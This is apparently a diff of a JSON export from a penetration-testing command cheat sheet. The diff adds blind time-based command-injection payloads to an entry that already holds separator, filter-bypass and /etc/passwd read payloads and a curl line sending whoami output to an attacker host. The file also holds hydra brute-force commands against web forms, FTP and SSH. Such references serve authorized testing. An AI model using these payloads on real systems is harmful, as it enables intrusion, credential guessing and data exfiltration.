@@ -40,7 +40,7 @@
       "service_port": "2121",
       "dns_server": "",
       "snmp_wordlist": "/usr/share/seclists/Discovery/SNMP/snmp.txt",
-      "file_extensions": "",
+      "file_extensions": ".php,.txt,.old,.bak,.zip",
       "db_name": "",
       "table_name": "",
       "jwt_file": "",
@@ -425,7 +425,7 @@
         "section": "web-application",
         "title": "Command Injection",
         "description": "",
-        "command": "# Separators\n; id\n\n| id\n|| id\n& id\n&& id\n`id`\n$(id)\n\n# Newline\n%0aid\n\n# Blind (out-of-band)\n; curl http://{{attacker_ip}}/$(whoami)\n; ping -c 1 {{attacker_ip}}\n\n# Bypass filters\nc'a't /etc/passwd\nc\\at /etc/passwd\ncat${IFS}/etc/passwd\n{cat,/etc/passwd}"
+        "command": "# Separators\n; id\n\n| id\n|| id\n& id\n&& id\n`id`\n$(id)\n\n# Newline\n%0aid\n\n# Blind (out-of-band)\n; curl http://{{attacker_ip}}/$(whoami)\n; ping -c 1 {{attacker_ip}}\n\n# Bypass filters\nc'a't /etc/passwd\nc\\at /etc/passwd\ncat${IFS}/etc/passwd\n{cat,/etc/passwd}\n\n# Blind\n;sleep 5\n;sleep 10 #testar diferentes tempos de resposta\n;test -r /etc/passwd && sleep 5 #confirma leitura de arquivo\n;sleep${IFS}5 #se espaços forem sanitizados"
       },
       {
         "id": "custom-1793558406790-nwa3na",
@@ -786,12 +786,12 @@
       },
       {
         "id": "custom-1795811432668-5dy227",
+        "section": "web-application",
         "title": "Password Brute Force",
         "description": "Diversos ataques usando hydra.",
-        "section": "web-application",
         "command": "# HTTPS POST\nhydra -L '{{users_file}}' -p '{{password}}' {{domain}} https-post-form \"{{http_path}}:{{http_param}}=^USER^&password=^PASS^:F=Incorrect\"\n\n# HTTP GET\nhydra -l {{username}} -P '{{pass_wordlist}}' {{domain}} http-get {{http_path}}\n\n# FTP / SSH / outros serviços\nhydra -l {{username}} -P '{{pass_wordlist}}' ftp://{{domain}} -s {{service_port}}"
       }
     ]
   },
-  "exportedAt": "2026-11-27T21:00:53.910Z"
+  "exportedAt": "2026-12-05T19:37:17.641Z"
 }
